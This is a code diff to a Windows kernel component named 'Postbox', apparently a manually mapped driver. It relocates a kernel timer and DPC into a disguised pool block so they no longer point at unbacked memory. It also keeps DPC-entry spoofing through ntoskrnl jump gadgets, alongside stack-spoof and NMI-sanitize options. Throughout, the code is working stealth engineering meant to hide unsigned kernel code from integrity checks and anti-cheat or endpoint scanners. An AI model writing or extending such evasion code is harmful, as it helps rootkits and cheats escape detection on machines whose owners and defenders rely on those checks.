@@ -57,8 +57,16 @@ struct PostboxWorkContext
     uint64_t Entry;                     // 0x00: nt work thunk target
     PostboxWork Work;                   // 0x08: actual WORK_QUEUE_ITEM
     uint64_t DpcEntry;                  // 0x28: nt DPC deref thunk target
+    PostboxTimer Timer;                 // 0x30: KTIMER, same pool block
+    PostboxDpc Dpc;                     // 0x70: KDPC, same pool block
 };
-static_assert(sizeof(PostboxWorkContext) == 0x30, "work context layout changed");
+static_assert(offsetof(PostboxWorkContext, DpcEntry) == 0x28,
+              "work context DPC entry moved");
+static_assert(offsetof(PostboxWorkContext, Timer) == 0x30,
+              "work context timer moved");
+static_assert(offsetof(PostboxWorkContext, Dpc) == 0x70,
+              "work context DPC moved");
+static_assert(sizeof(PostboxWorkContext) == 0xB0, "work context layout changed");
 
 using FnKeInitializeTimerEx = void (*)(PostboxTimer*, int32_t);
 using FnKeInitializeDpc = void (*)(PostboxDpc*, void (*)(void*, void*, void*, void*), void*);
@@ -344,8 +352,12 @@ struct PostboxState
 {
     PostboxConfig Cfg;
     pb::PostboxKeys Keys;
-    PostboxTimer Timer;
-    PostboxDpc Dpc;
+    // The KTIMER/KDPC live in the detached KFWk pool block, not this page. The
+    // pad preserves the historical state-page offsets (E3 is pinned at 0x308)
+    // while keeping the page free of the timer-table objects.
+    PostboxTimer* Timer;
+    PostboxDpc* Dpc;
+    uint8_t TimerDpcPad[0x70];
     PostboxWorkContext* WorkCtx;
     uint64_t WorkJump;
     void* Process;
@@ -2762,7 +2774,7 @@ static void PostboxCancel()
     // quiesce + final-cancel sequence below.
     __atomic_fetch_add(&PostboxTimerGen, 1, __ATOMIC_SEQ_CST);
 #endif
-    PostboxCancelTimer(&PostboxStatePtr->Timer);
+    PostboxCancelTimer(PostboxStatePtr->Timer);
     PostboxFlushQueuedDpcs();
 #ifdef POSTBOX_ONESHOT_TIMER
     // Quiesce: wait for every in-flight DPC instance to return before the final
@@ -2774,7 +2786,7 @@ static void PostboxCancel()
         if (__atomic_load_n(&PostboxDpcRefs, __ATOMIC_ACQUIRE) == 0) break;
         __builtin_ia32_pause();
     }
-    PostboxCancelTimer(&PostboxStatePtr->Timer);
+    PostboxCancelTimer(PostboxStatePtr->Timer);
 #endif
 #ifdef NMI_SANITIZE
     PostboxNmiSanitizeStop(PostboxStatePtr);
@@ -2815,11 +2827,11 @@ static bool PostboxArm(uint32_t PeriodMs, uint32_t ToleranceMs, bool FromDpc = f
         // DPC context does not have the worker's r15 shadow top; the timer set stays
         // direct there, per PostboxQueueWorkItem.
         return ((FnKeSetCoalescableTimer) g_KeSetCoalescableTimer)(
-            &PostboxStatePtr->Timer, Due, Period, ToleranceMs, &PostboxStatePtr->Dpc) == 0;
+            PostboxStatePtr->Timer, Due, Period, ToleranceMs, PostboxStatePtr->Dpc) == 0;
     }
 #endif
     return PostboxSetCoalescableTimer(
-        &PostboxStatePtr->Timer, Due, Period, ToleranceMs, &PostboxStatePtr->Dpc) == 0;
+        PostboxStatePtr->Timer, Due, Period, ToleranceMs, PostboxStatePtr->Dpc) == 0;
 }
 
 // Slow the timer after a run of idle polls. Also called on a failed lookup/header read.
@@ -3224,15 +3236,15 @@ static void PostboxInstallDpcSpoof(PostboxState* S)
         // KDPC.DeferredRoutine = nt `jmp [rdx]` thunk; DeferredContext points
         // at the detached context's DpcEntry, which holds the mapped routine.
         S->WorkCtx->DpcEntry = (uint64_t) (uintptr_t) &PostboxDpcRoutine;
-        S->Dpc.DeferredRoutine = (void*) (uintptr_t) Deref;
-        S->Dpc.DeferredContext = (void*) &S->WorkCtx->DpcEntry;
+        S->Dpc->DeferredRoutine = (void*) (uintptr_t) Deref;
+        S->Dpc->DeferredContext = (void*) &S->WorkCtx->DpcEntry;
     }
     else
     {
         // Fallback: the direct nt jump thunk still hides the KDPC field, but
         // DeferredContext remains the mapped routine.
-        S->Dpc.DeferredRoutine = (void*) (uintptr_t) Gadget;
-        S->Dpc.DeferredContext = (void*) (uintptr_t) &PostboxDpcRoutine;
+        S->Dpc->DeferredRoutine = (void*) (uintptr_t) Gadget;
+        S->Dpc->DeferredContext = (void*) (uintptr_t) &PostboxDpcRoutine;
     }
     S->WorkJump = PostboxNmiFindWorkJumpGadget(Nt, NtSize);
     print(INFO("Postbox: DPC entry spoofed (%p deref %p), work entry thunk %p"),
@@ -3644,8 +3656,10 @@ static void PostboxPollAttached(void* MailboxProcess)
         St.PsLoadedModuleList = PostboxStatePtr->Caches.PsLoadedModuleList;
         St.ApcNeutralized = PostboxStatePtr->NmiSanitize.ApcNeutralized;
         St.ThreadStartSpoofed = PostboxStatePtr->NmiSanitize.ThreadStartSpoofed;
-        St.DpcDeferredRoutine = (uint64_t) (uintptr_t) PostboxStatePtr->Dpc.DeferredRoutine;
-        St.DpcDeferredContext = (uint64_t) (uintptr_t) PostboxStatePtr->Dpc.DeferredContext;
+        St.DpcDeferredRoutine = PostboxStatePtr->Dpc
+            ? (uint64_t) (uintptr_t) PostboxStatePtr->Dpc->DeferredRoutine : 0;
+        St.DpcDeferredContext = PostboxStatePtr->Dpc
+            ? (uint64_t) (uintptr_t) PostboxStatePtr->Dpc->DeferredContext : 0;
         St.DpcEntry = PostboxStatePtr->WorkCtx
             ? PostboxStatePtr->WorkCtx->DpcEntry : 0;
         __builtin_memcpy(PostboxStatePtr->Stage, &St, sizeof(St));
@@ -4101,10 +4115,14 @@ bool PostboxStart(const PostboxConfig* Config)
         Ctx->Work.WorkerRoutine = (void*) &PostboxWorkEntry;
         Ctx->Work.Parameter = Ctx;
         PostboxStatePtr->WorkCtx = Ctx;
+        // The timer/DPC now live in the same KFWk block, so the timer table
+        // points at pool, not at the unbacked state page. No new tag/block.
+        PostboxStatePtr->Timer = &Ctx->Timer;
+        PostboxStatePtr->Dpc = &Ctx->Dpc;
     }
 
-    PostboxInitializeTimer(&PostboxStatePtr->Timer, 0);   // NotificationTimer
-    PostboxInitializeDpc(&PostboxStatePtr->Dpc, &PostboxDpcRoutine, nullptr);
+    PostboxInitializeTimer(PostboxStatePtr->Timer, 0);   // NotificationTimer
+    PostboxInitializeDpc(PostboxStatePtr->Dpc, &PostboxDpcRoutine, nullptr);
 #if defined(STACK_SPOOF) && defined(NMI_SANITIZE)
     // Must run after KeInitializeDpc: that call overwrites DeferredRoutine and
     // DeferredContext. The install only rewrites those two fields; the timer is
@@ -4181,7 +4199,7 @@ void PostboxStop()
         // before releasing the state page.
         if (PostboxStatePtr)
         {
-            PostboxCancelTimer(&PostboxStatePtr->Timer);
+            PostboxCancelTimer(PostboxStatePtr->Timer);
             PostboxFlushQueuedDpcs();
         }
         PostboxReleaseProcess();
@@ -4212,7 +4230,7 @@ void PostboxStop()
     }
 
     // Quiesced: cancel/flush again to cover the re-arm window, then release.
-    PostboxCancelTimer(&PostboxStatePtr->Timer);
+    PostboxCancelTimer(PostboxStatePtr->Timer);
     PostboxFlushQueuedDpcs();
     PostboxFreeStage();
     PostboxReleaseProcess();
